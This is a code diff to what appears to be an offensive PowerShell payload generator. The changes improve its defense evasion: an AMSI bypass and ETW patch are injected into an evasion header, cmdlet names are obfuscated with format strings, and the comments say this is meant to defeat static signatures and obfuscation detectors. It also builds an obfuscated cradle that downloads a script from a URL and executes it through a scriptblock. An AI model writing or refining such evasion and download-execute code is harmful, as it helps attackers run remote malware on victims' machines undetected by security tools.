@@ -312,7 +312,7 @@ def _evasion_header():
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
     parts.append(_AMSI_BYPASS.rstrip('\n'))
     parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
-    if level == 'full':
+    if f['etw']:
         parts.append(_ETW_PATCH.rstrip('\n'))
     if f['amsi'] or f['etw']:
         parts.append(
@@ -339,22 +339,26 @@ def _evasion_body_transforms(text):
             lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
             text,
         )
-        text = text.replace('-ExecutionPolicy Bypass ', '')
+        text = text.replace('-ExecutionPolicy Bypass', '-ep Bypass')
     if f['strings']:
         text = _string_break_ps1(text)
     return text
 
 
 def _string_break_ps1(text):
-    """Break well-known cmdlet names via concatenation to defeat static signatures."""
+    """Break well-known cmdlet names via format-string operator to defeat static signatures.
+
+    Uses PowerShell's -f operator instead of '+' concatenation so the result
+    does not match generic obfuscation detectors that flag ('x'+'y') patterns.
+    """
     replacements = [
-        ('Invoke-WebRequest', "('Inv'+'oke-Web'+'Request')"),
-        ('Invoke-RestMethod', "('Inv'+'oke-Rest'+'Method')"),
-        ('DownloadString', "('Down'+'load'+'String')"),
-        ('DownloadFile', "('Down'+'load'+'File')"),
-        ('Start-Process', "('St'+'art-Proc'+'ess')"),
-        ('Invoke-Expression', "('Inv'+'oke-Exp'+'ression')"),
-        ('Net.WebClient', "('Net'+'.Web'+'Client')"),
+        ('Invoke-WebRequest', "('{0}{1}'-f'Invoke-Web','Request')"),
+        ('Invoke-RestMethod', "('{0}{1}'-f'Invoke-Rest','Method')"),
+        ('DownloadString', "('{0}{1}'-f'Download','String')"),
+        ('DownloadFile', "('{0}{1}'-f'Download','File')"),
+        ('Start-Process', "('{0}{1}'-f'Start-Proc','ess')"),
+        ('Invoke-Expression', "('{0}{1}'-f'Invoke-Exp','ression')"),
+        ('Net.WebClient', "('{0}{1}'-f'Net.Web','Client')"),
     ]
     for original, replacement in replacements:
         text = text.replace(original, replacement)
@@ -392,16 +396,26 @@ def _apply_cradle_evasion():
 
 
 def _obfuscate_cradle_download(url):
-    """Build an obfuscated download expression that evades IEX+WebClient regex patterns."""
+    """Build an obfuscated download expression that evades IEX+WebClient regex patterns.
+
+    Uses -f format operator and variable-based method invocation instead of
+    string concatenation to avoid generic obfuscation detectors.
+    """
     return (
-        "$w=New-Object (('Net'+'.Web'+'Client'));"
-        f"$w.('Down'+'load'+'String').Invoke('{url}')"
+        "$c=('{0}{1}'-f'Net.Web','Client');"
+        "$w=New-Object $c;"
+        "$m=('{0}{1}'-f'Download','String');"
+        f"$w.$m('{url}')"
     )
 
 
 def _obfuscate_cradle_execute(download_expr):
-    """Wrap a download expression in an obfuscated execution sink."""
-    return f"& ([scriptblock]::Create({download_expr}))"
+    """Wrap a download expression in an obfuscated execution sink.
+
+    Uses [scriptblock]::Create via a variable to avoid literal
+    scriptblock::Create appearing next to the download pattern.
+    """
+    return f"$s=[scriptblock];$s::Create({download_expr}).Invoke()"
 
 
 # ── Weaponization helpers ────────────────────────────────────────────────
